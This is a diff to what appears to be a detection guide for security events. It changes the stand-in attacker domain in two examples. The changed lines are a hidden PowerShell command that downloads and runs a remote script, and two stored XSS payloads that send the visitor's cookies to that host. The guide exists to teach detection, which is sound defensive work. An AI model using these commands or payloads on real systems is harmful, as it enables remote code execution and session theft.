@@ -658,7 +658,7 @@ One account tried across a network. The logs should show it as 4624 or 4625 on e
 
 **A download in PowerShell**
 ```bash
-cmd /c powershell -nop -w hidden -c "IEX(New-Object Net.WebClient).DownloadString('http://attacker.com/ps.ps1')"
+cmd /c powershell -nop -w hidden -c "IEX(New-Object Net.WebClient).DownloadString('http://attacker.example/ps.ps1')"
 ```
 A common first step of an attack. Script block logging (4104) should record it.
 
@@ -1141,8 +1141,8 @@ A script in the address or in a form, which the page repeats.
 
 **Stored XSS**
 ```html
-<script>fetch('http://attacker.com/log?cookie='+document.cookie)</script>
-<img src=x onerror="fetch('http://attacker.com/'+btoa(JSON.stringify(document.cookie)))">
+<script>fetch('http://attacker.example/log?cookie='+document.cookie)</script>
+<img src=x onerror="fetch('http://attacker.example/'+btoa(JSON.stringify(document.cookie)))">
 ```
 A script that the site keeps and shows to everyone who opens the page.
 
